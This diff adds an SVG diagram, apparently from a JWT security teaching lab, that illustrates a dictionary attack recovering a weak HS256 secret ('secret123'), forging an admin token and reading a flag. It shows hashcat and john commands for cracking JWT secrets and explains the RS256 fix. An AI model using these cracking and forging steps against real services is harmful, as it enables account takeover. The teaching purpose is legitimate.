@@ -1,0 +1,110 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1280 680" font-family="'Inter', 'Helvetica Neue', Arial, sans-serif">
+  <defs>
+    <filter id="shadow" x="-5%" y="-5%" width="110%" height="115%">
+      <feGaussianBlur in="SourceAlpha" stdDeviation="4"/>
+      <feOffset dx="0" dy="3" result="offsetblur"/>
+      <feComponentTransfer><feFuncA type="linear" slope="0.25"/></feComponentTransfer>
+      <feMerge><feMergeNode/><feMergeNode in="SourceGraphic"/></feMerge>
+    </filter>
+    <marker id="arrow-red" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 0 L 10 5 L 0 10 z" fill="#dc2626"/>
+    </marker>
+    <marker id="arrow-green" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 0 L 10 5 L 0 10 z" fill="#059669"/>
+    </marker>
+  </defs>
+  <rect width="1280" height="680" fill="#f8fafc"/>
+  <text x="640.0" y="46" text-anchor="middle" font-size="24" font-weight="700" fill="#0f172a">Attack #3 — Weak HMAC secret brute-force</text>
+  <text x="640.0" y="74" text-anchor="middle" font-size="14" font-family="'Inter', 'Helvetica Neue', Arial, sans-serif" fill="#64748b">Dictionary attack recovers the secret &quot;secret123&quot; and mints an admin token.</text>
+  <g filter="url(#shadow)">
+<rect x="80" y="120" width="780" height="510" rx="10" fill="#0f172a" stroke="#dc2626" stroke-width="2.5"/>
+<rect x="80" y="120" width="780" height="34" rx="10" fill="#1e293b"/>
+<rect x="80" y="144" width="780" height="10" fill="#1e293b"/>
+</g>
+<circle cx="98" cy="137" r="6" fill="#ef4444"/>
+<circle cx="118" cy="137" r="6" fill="#f59e0b"/>
+<circle cx="138" cy="137" r="6" fill="#10b981"/>
+<text x="470.0" y="142" text-anchor="middle" font-size="12" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" fill="#94a3b8">attacker ~ brute-force</text>
+<rect x="712.0" y="127" width="138.0" height="20" rx="10" fill="#7f1d1d"/><text x="781.0" y="141" text-anchor="middle" font-size="10" font-weight="700" font-family="'Inter', 'Helvetica Neue', Arial, sans-serif" fill="#fecaca">VULNERABLE :4000</text>
+<text x="98" y="176" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#67e8f9">$ </tspan>
+<tspan fill="#e2e8f0">./attacks/03-weak-secret-bruteforce.sh</tspan>
+</text>
+<text x="98" y="196" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#4ade80">[+] Logging in as alice to capture a real HS256 token...</text>
+<text x="98" y="216" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="12" font-weight="400" fill="#94a3b8">    token: eyJhbGciOiJIUzI1Ni…cDrcC5LWd1QLT8pyZjCMAQraq-nGpVnV5Oh9OzdlVXU</text>
+<text x="98" y="236" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#e2e8f0"></text>
+<text x="98" y="256" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#4ade80">[+] Trying a small wordlist...</text>
+<text x="98" y="276" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#e2e8f0">    </tspan>
+<tspan fill="#94a3b8">&quot;123456&quot;</tspan>
+<tspan fill="#94a3b8">   → no</tspan>
+</text>
+<text x="98" y="296" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#e2e8f0">    </tspan>
+<tspan fill="#94a3b8">&quot;password&quot;</tspan>
+<tspan fill="#94a3b8"> → no</tspan>
+</text>
+<text x="98" y="316" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#e2e8f0">    </tspan>
+<tspan fill="#94a3b8">&quot;letmein&quot;</tspan>
+<tspan fill="#94a3b8">  → no</tspan>
+</text>
+<text x="98" y="336" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#e2e8f0">    </tspan>
+<tspan fill="#94a3b8">&quot;admin&quot;</tspan>
+<tspan fill="#94a3b8">    → no</tspan>
+</text>
+<text x="98" y="356" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#e2e8f0">    </tspan>
+<tspan fill="#94a3b8">&quot;secret&quot;</tspan>
+<tspan fill="#94a3b8">   → no</tspan>
+</text>
+<text x="98" y="376" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="700" xml:space="preserve">
+<tspan fill="#e2e8f0">    </tspan>
+<tspan fill="#4ade80">&quot;secret123&quot;</tspan>
+<tspan fill="#4ade80"> → MATCH</tspan>
+</text>
+<text x="98" y="396" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#4ade80"></text>
+<text x="98" y="416" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#4ade80">[+] Cracked secret: secret123</text>
+<text x="98" y="436" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#4ade80">[+] Forging an admin token with the recovered secret...</text>
+<text x="98" y="456" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#e2e8f0"></text>
+<text x="98" y="476" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#67e8f9">$ </tspan>
+<tspan fill="#e2e8f0">curl -H &quot;Authorization: Bearer $FORGED&quot; :4000/admin</tspan>
+</text>
+<text x="98" y="496" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="700" xml:space="preserve">
+<tspan fill="#e2e8f0">{&quot;secret&quot;:</tspan>
+<tspan fill="#facc15">&quot;flag{admin-area-vulnerable}&quot;</tspan>
+<tspan fill="#e2e8f0">}</tspan>
+</text>
+      <g>
+        <rect x="900" y="120" width="300" height="510" rx="10" fill="#ffffff" stroke="#e2e8f0"/>
+        <text x="920" y="148" font-size="13" font-weight="700" fill="#0f172a">In a real engagement</text>
+
+        <rect x="920" y="162" width="260" height="88" rx="6" fill="#0f172a"/>
+        <text x="934" y="182" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="11" fill="#4ade80">hashcat</text>
+        <text x="934" y="200" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="10" fill="#e2e8f0">echo "$TOKEN" &gt; jwt.txt</text>
+        <text x="934" y="216" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="10" fill="#e2e8f0">hashcat -a 0 -m 16500 \</text>
+        <text x="934" y="232" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="10" fill="#e2e8f0">  jwt.txt rockyou.txt</text>
+
+        <rect x="920" y="262" width="260" height="88" rx="6" fill="#0f172a"/>
+        <text x="934" y="282" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="11" fill="#4ade80">john</text>
+        <text x="934" y="300" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="10" fill="#e2e8f0">john --format=HMAC-SHA256 \</text>
+        <text x="934" y="316" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="10" fill="#e2e8f0">  jwt.txt --wordlist=rockyou</text>
+
+        <text x="920" y="380" font-size="12" font-weight="700" fill="#0f172a">Why HMAC fails here</text>
+        <text x="920" y="400" font-size="11" fill="#475569">HS256 security reduces to the</text>
+        <text x="920" y="416" font-size="11" fill="#475569">entropy of the secret. A token</text>
+        <text x="920" y="432" font-size="11" fill="#475569">gives an attacker a hash to crack</text>
+        <text x="920" y="448" font-size="11" fill="#475569">offline at full GPU speed.</text>
+
+        <text x="920" y="482" font-size="12" font-weight="700" fill="#0f172a">Fix (secure-api)</text>
+        <text x="920" y="502" font-size="11" fill="#475569">No HMAC at all. RS256 tokens are</text>
+        <text x="920" y="518" font-size="11" fill="#475569">signed by a 2048-bit RSA private</text>
+        <text x="920" y="534" font-size="11" fill="#475569">key that never leaves the server.</text>
+        <text x="920" y="550" font-size="11" fill="#475569">Even if the pub key leaks (as</text>
+        <text x="920" y="566" font-size="11" fill="#475569">intended), forgery = breaking RSA.</text>
+      </g>
+    
+</svg>
